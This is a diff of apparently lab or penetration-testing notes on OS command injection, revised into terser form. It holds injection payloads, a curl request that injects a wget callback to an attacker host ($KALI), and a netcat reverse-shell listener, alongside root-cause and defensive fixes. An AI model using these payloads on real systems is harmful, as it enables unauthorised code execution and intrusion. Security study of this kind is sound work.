@@ -1,35 +1,35 @@
-# Initial Access — Command Injection
+# Command Injection
 
-Observed on ~3 hosts. User-controlled input reached an OS command or a library that shells
-out, yielding direct code execution — in a configuration panel, a PDF-generation endpoint,
-and a monitoring tool.
+User input reaching an OS command (or a library that shells out) → direct execution.
+~3 boxes — a config panel, a PDF endpoint, a monitoring tool.
 
-## The pattern
+## Inject
 
-1. Find a feature that processes user input through a system command (file conversion, PDF
-   rendering, network tools, config fields).
-2. Inject shell metacharacters to append your own command.
-3. Route the payload at the **exact backend endpoint** that invokes the vulnerable call —
-   not the site root. In one case the homepage only served static frontend; the injection
-   had to hit the specific generation endpoint where the vulnerable library was invoked.
+```bash
+; id            | id            `id`           $(id)
+%0a id          # newline, when the field strips ; and |
+```
 
-## Lessons learned
+Aim at the **exact backend endpoint** that invokes the command, not the site root — on one
+box the homepage was static frontend and the bug lived on the generation endpoint (`/pdf`).
 
-- Confirm execution out-of-band (callback to your HTTP server) before a reverse shell.
-- Library-level injection (e.g. a PDF toolkit invoked by the app) counts — fingerprint the
-  components a feature uses, not just the app itself.
+## Verify out-of-band, then shell
 
-## Root cause
+```bash
+# confirm execution before going loud:
+curl "http://$TARGET/gen?name=;wget+http://$KALI/ping"
+# then a revshell from revshells.com, caught with rlwrap -r nc -nlvp PORT
+```
 
-Unsanitised input concatenated into a shell command, or passed to a library that itself
-shells out unsafely.
+Library-level injection counts — fingerprint the components a feature uses (e.g. the PDF
+toolkit), not just the app.
 
-## Defensive remediation
+## Root cause & fix
 
-- **Avoid shelling out.** Use native language APIs/libraries instead of invoking shell
-  commands with user data.
-- **If a command is unavoidable:** pass arguments as an array/exec-style call (no shell
-  interpretation), with a strict allow-list of values — never string-concatenate input.
-- **Drop privileges** for any helper process and sandbox it (seccomp/containers).
-- **Patch vulnerable libraries** that shell out internally.
-- **Monitor** for child-process spawns from web service accounts (`sh`, `bash`, `nc`).
+Unsanitised input concatenated into a shell command, or a library that shells out unsafely.
+
+**Fix (blue team):** don't shell out — use native APIs; if unavoidable, exec-style array
+calls (no shell) with an allow-list, never string concatenation; drop privileges + sandbox;
+patch vulnerable libs; alert on child processes from web accounts.
+
+*— boaz*
